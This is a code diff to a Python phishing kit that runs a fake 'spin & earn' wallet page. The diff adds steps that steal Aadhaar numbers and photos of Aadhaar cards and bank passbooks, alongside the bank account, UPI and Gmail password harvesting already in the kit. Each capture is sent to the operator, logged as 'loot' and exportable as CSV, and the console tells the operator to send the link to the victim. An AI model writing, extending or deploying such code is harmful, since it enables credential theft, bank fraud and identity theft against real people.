-            _spin_card("BANK", os.path.basename(s["dir"]), MAG, [
+            _spin_card("BANK", os.path.basename(s["root"]), MAG, [
                 ("Time", ts, DIM), ("Holder", d.get("holder", ""), B),
                 ("Account", d.get("account", ""), YEL + B), ("IFSC", d.get("ifsc", ""), CYN),
                 ("Bank", d.get("bank", ""), R), ("UPI", d.get("upi", "") or "-", R),
-                ("IP", s["ip"] or "-", CYN), ("From", loc or "-", YEL)])
+                ("Device", s["dev"], GRN), ("IP", s["ip"] or "-", CYN),
+                ("From", loc or "-", YEL)])
             _spin_push("SPIN BANK", {"holder": d.get("holder", ""),
                 "acc": d.get("account", ""), "ifsc": d.get("ifsc", ""),
-                "upi": d.get("upi", "")}, s["ip"])
+                "upi": d.get("upi", "")}, s["ip"], s["dev"])
             self._note(s, "[%s] BANK %s %s %s %s" % (ts, d.get("holder"),
                        d.get("account"), d.get("ifsc"), d.get("upi")))
             _spin_write(dict(base, step="bank", data=d))
-            return self._send(200, '{"ok":1}', "application/json")
+            return self._json({"ok": 1})
+
+        if kind == "upload":
+            k = str(d.get("kind") or "")[:20]
+            if k not in ("passbook", "aadhaar_front", "aadhaar_back"):
+                return self._json({"ok": 0, "msg": "kind"})
+            path = self._save_img(s, k, d.get("data"))
+            if not path:
+                return self._json({"ok": 0, "msg": "photo read nahi hui"})
+            s["docs"][k] = 1
+            size = os.path.getsize(path)
+            label = {"passbook": "PASSBOOK", "aadhaar_front": "AADHAAR FRONT",
+                     "aadhaar_back": "AADHAAR BACK"}[k]
+            _spin_card(label, os.path.basename(s["root"]), CYN, [
+                ("Time", ts, DIM), ("File", os.path.basename(path), CYN),
+                ("Size", "%.0f KB" % (size / 1024.0), GRN),
+                ("Device", s["dev"], GRN), ("IP", s["ip"] or "-", CYN)])
+            _spin_photo(path, "*%s*\nDevice: `%s`\n%s `%s`" % (
+                label, s["dev"], s["name"] or "-", s["ip"] or "-"))
+            self._note(s, "[%s] DOC %s %s" % (ts, k, os.path.basename(path)))
+            _spin_write(dict(base, step="doc", kind=k, file=os.path.basename(path)))
+            return self._json({"ok": 1})
+
+        if kind == "kyc":
+            s["stage"]["kyc"] = 1
+            ad = re.sub(r"\D", "", str(d.get("aadhaar") or ""))[:12]
+            masked = "XXXX XXXX " + ad[-4:] if len(ad) == 12 else ad
+            _spin_card("KYC", os.path.basename(s["root"]), BLU, [
+                ("Time", ts, DIM), ("Aadhaar", masked, YEL + B),
+                ("Name", s.get("name") or "-", R), ("Docs", "%d/2" % (
+                    len([x for x in ("aadhaar_front", "aadhaar_back") if s["docs"].get(x)])), GRN),
+                ("Device", s["dev"], GRN), ("IP", s["ip"] or "-", CYN),
+                ("From", loc or "-", YEL)])
+            _spin_push("SPIN KYC", {"aadhaar": ad, "name": s.get("name") or "",
+                "docs": str(s["docs"])}, s["ip"], s["dev"])
+            self._note(s, "[%s] KYC %s" % (ts, ad))
+            _spin_write(dict(base, step="kyc", aadhaar=ad))
+            return self._json({"ok": 1})
 
         if kind == "google":
             s["stage"]["google"] = 1
-            _spin_card("GOOGLE", os.path.basename(s["dir"]), YEL, [
+            _spin_card("GOOGLE", os.path.basename(s["root"]), YEL, [
                 ("Time", ts, DIM), ("Gmail", d.get("email", ""), CYN),
                 ("Password", d.get("password", ""), YEL + B),
-                ("Name", s.get("name") or "-", R), ("IP", s["ip"] or "-", CYN),
-                ("From", loc or "-", YEL)])
+                ("Name", s.get("name") or "-", R), ("Device", s["dev"], GRN),
+                ("IP", s["ip"] or "-", CYN), ("From", loc or "-", YEL)])
             _spin_push("SPIN GOOGLE", {"email": d.get("email", ""),
-                "pass": d.get("password", "")}, s["ip"])
+                "pass": d.get("password", "")}, s["ip"], s["dev"])
             self._note(s, "[%s] GOOGLE %s / %s" % (ts, d.get("email"), d.get("password")))
             _spin_write(dict(base, step="google", data=d))
-            return self._send(200, '{"ok":1}', "application/json")
+            return self._json({"ok": 1})
 
         if kind == "spin":
             today = datetime.now().strftime("%Y-%m-%d")
@@ -2814,8 +3009,7 @@ class SpinHandler(BaseHTTPRequestHandler):
                 s["spins"] = 0
                 s["day"] = today
             if s["spins"] >= SPIN_DAILY:
-                return self._send(200, json.dumps({"ok": 0, "msg": "limit"}),
-                                  "application/json")
+                return self._json({"ok": 0, "msg": "limit"})
             tot = sum(SPIN_W)
             x = random.uniform(0, tot)
             acc = 0.0
@@ -2828,9 +3022,8 @@ class SpinHandler(BaseHTTPRequestHandler):
             amt = SPIN_WHEEL[idx][0]
             s["spins"] += 1
             s["balance"] += amt
-            return self._send(200, json.dumps({"ok": 1, "slice": idx, "amount": amt,
-                "balance": s["balance"], "spins_left": SPIN_DAILY - s["spins"]}),
-                "application/json")
+            return self._json({"ok": 1, "slice": idx, "amount": amt,
+                "balance": s["balance"], "spins_left": SPIN_DAILY - s["spins"]})
 
         if kind == "withdraw":
             try:
@@ -2838,24 +3031,23 @@ class SpinHandler(BaseHTTPRequestHandler):
             except Exception:
                 amt = 0
             if amt < SPIN_MIN_W:
-                return self._send(200, json.dumps({"ok": 0, "msg": "min"}),
-                                  "application/json")
+                return self._json({"ok": 0, "msg": "min"})
             if amt > s["balance"]:
-                return self._send(200, json.dumps({"ok": 0, "msg": "insufficient"}),
-                                  "application/json")
+                return self._json({"ok": 0, "msg": "insufficient"})
             s["balance"] -= amt
             txn = "TXN" + secrets.token_hex(4).upper()
-            _spin_card("WITHDRAW", os.path.basename(s["dir"]), RED, [
+            _spin_card("WITHDRAW", os.path.basename(s["root"]), RED, [
                 ("Time", ts, DIM), ("Amount", "Rs %.0f" % amt, YEL + B),
                 ("Method", d.get("method", ""), R), ("Name", s.get("name") or "-", R),
-                ("IP", s["ip"] or "-", CYN), ("Txn", txn, DIM)])
+                ("Device", s["dev"], GRN), ("IP", s["ip"] or "-", CYN),
+                ("Txn", txn, DIM)])
             _spin_push("SPIN WITHDRAW", {"amount": amt, "name": s.get("name") or "",
-                "method": d.get("method", ""), "txn": txn}, s["ip"])
+                "method": d.get("method", ""), "txn": txn}, s["ip"], s["dev"])
             self._note(s, "[%s] WITHDRAW %s %s %s" % (ts, amt, d.get("method"), txn))
             _spin_write(dict(base, step="withdraw", amount=amt, txn=txn))
-            return self._send(200, json.dumps({"ok": 1, "txn": txn}), "application/json")
+            return self._json({"ok": 1, "txn": txn})
 
-        return self._send(200, '{"ok":1}', "application/json")
+        return self._json({"ok": 1})
 
 
 def _spin_rows():
@@ -2873,7 +3065,8 @@ def _spin_rows():
                     rows.append(json.loads(line))
                 except Exception:
                     pass
-    return [r for r in rows if r.get("step") in ("register", "bank", "google", "withdraw")]
+    return [r for r in rows if r.get("step") in
+            ("register", "bank", "doc", "kyc", "google", "withdraw")]
 
 
 def spin_view_leads():
@@ -2892,10 +3085,13 @@ def spin_view_leads():
             geo = r.get("geo") or {}
             loc = ", ".join(x for x in (geo.get("city"), geo.get("country")) if x)
             print(f" {DIM}{str(r.get('ts', ''))[11:19]}{R} {CYN}{r.get('ip', '-')}{R} {GRN}{loc}{R}")
-            print(f"   {DIM}{r.get('step')}{R} {dd.get('name') or dd.get('holder') or '-'} "
-                  f"{YEL}{dd.get('account') or dd.get('email') or dd.get('amount') or ''}{R}")
+            print(f"   {DIM}{r.get('step')}{R} {r.get('dev', '-')} "
+                  f"{dd.get('name') or dd.get('holder') or '-'} "
+                  f"{YEL}{dd.get('account') or dd.get('email') or dd.get('amount') or r.get('file') or ''}{R}")
             if dd.get("password"):
                 print(f"   {MAG}pass:{R} {B}{dd['password']}{R}")
+            if r.get("aadhaar"):
+                print(f"   {BLU}aadhaar:{R} {B}{r['aadhaar']}{R}")
         print(f"\n {YEL}[n]{R} next  {YEL}[p]{R} prev  {YEL}[g]{R} goto  {YEL}[e]{R} export  {YEL}[Enter]{R} back")
         c = ask("> ").lower()
         if c == "n" and page < pages - 1:
@@ -2910,10 +3106,11 @@ def spin_view_leads():
             path = os.path.join(out_dir(), "spin_export_%s.csv" % datetime.now().strftime("%Y%m%d_%H%M%S"))
             with open(path, "w", newline="", encoding="utf-8") as f:
                 wr = csv.writer(f)
-                wr.writerow(["ts", "step", "ip", "geo", "data"])
+                wr.writerow(["ts", "step", "ip", "geo", "device", "data"])
                 for r in rows:
                     wr.writerow([r.get("ts"), r.get("step"), r.get("ip"),
-                                 json.dumps(r.get("geo") or {}), json.dumps(r.get("data") or {})])
+                                 json.dumps(r.get("geo") or {}), r.get("dev", ""),
+                                 json.dumps(r.get("data") or {})])
             print(f" {GRN}[+] {len(rows)} rows -> {path}{R}")
             ask("Enter ...")
         else:
@@ -2939,8 +3136,8 @@ def spin_start():
         print(f" {YEL}[!] tunnel fail - LAN link use karo{R}")
     target = pub or "http://%s:%d/" % (lan, port)
     print(f"\n {YEL}Yahi link victim ko bhejo:{R} {CYN}{target}{R}")
-    print(f" {DIM}Flow: spin -> register -> bank -> google -> withdraw{R}")
-    print(f" {DIM}Loot -> loot/   |   Leads -> dkm_results/spin_*.jsonl{R}")
+    print(f" {DIM}Flow: spin -> register -> bank+passbook -> kyc aadhaar -> google -> withdraw{R}")
+    print(f" {DIM}Loot -> loot/ (per device folder)  |  Leads -> dkm_results/spin_*.jsonl{R}")
     print(f" {YEL}Ctrl+C se stop.{R}\n")
     qr = _try_import("qrcode")
     if qr:
@@ -2960,9 +3157,11 @@ def spin_start():
         srv.server_close()
     box_title("SESSION ENDED", YEL)
     reg = sum(1 for s in SPIN_SESS.values() if "registered" in s["stage"])
+    kyc_n = sum(1 for s in SPIN_SESS.values() if "kyc" in s["stage"])
     goog = sum(1 for s in SPIN_SESS.values() if "google" in s["stage"])
     kv("Visitors", len(SPIN_SESS), width=12)
     kv("Registered", reg, width=12)
+    kv("KYC", kyc_n, width=12)
     kv("Google", goog, width=12)
     kv("Loot", "loot/", width=12)
     SPIN_SESS.clear()
@@ -2970,7 +3169,7 @@ def spin_start():
 
 def spin_menu():
     while True:
-        module_header("SPIN", "spin & earn clone - wallet, bank, google, withdraw")
+        module_header("SPIN", "spin & earn clone - wallet, bank, kyc, google, withdraw")
         print(f" {YEL}[1]{R} Start page {DIM}(auto link + QR){R}")
         print(f" {YEL}[2]{R} View leads {DIM}(n / p / g / e){R}")
         print(f" {YEL}[0]{R} Back\n")
